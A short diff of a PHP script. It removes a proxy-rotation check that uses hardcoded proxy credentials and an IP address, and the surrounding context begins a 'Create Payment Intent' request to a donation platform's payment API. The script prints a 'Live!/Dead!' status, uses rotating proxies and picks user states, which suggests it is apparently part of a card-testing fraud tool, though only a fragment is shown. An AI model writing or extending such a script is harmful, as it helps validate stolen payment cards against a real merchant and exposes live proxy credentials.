@@ -63,22 +63,6 @@ if ($rawUser) {
     $state = $states[$stateName] ?? "KY";
 }
 
-// 3. Proxy Rotation Validation
-$rp1 = ['PMaDTXz0cxSUrqQBh-country-in-filter-medium:hnOxcRV22UpVRhR']; 
-$rotate = $rp1[array_rand($rp1)];
-
-$ch = curl_init('https://api.ipify.org/');
-curl_setopt_array($ch, [
-    CURLOPT_RETURNTRANSFER => true,
-    CURLOPT_PROXY          => '135.148.150.32:8080',
-    CURLOPT_PROXYUSERPWD   => $rotate,
-    CURLOPT_TIMEOUT        => 10
-]);
-$ipCheck = curl_exec($ch);
-curl_close($ch);
-
-echo '[ IP: ' . ($ipCheck ? "Live! ✅" : "Dead! ❌") . ' ] ';
-
 // 4. Gateway Request 1: Create Payment Intent
 $ch1 = curl_init('https://api.givesome.gives/api/payment/paymentIntent');
 $postBody1 = json_encode([
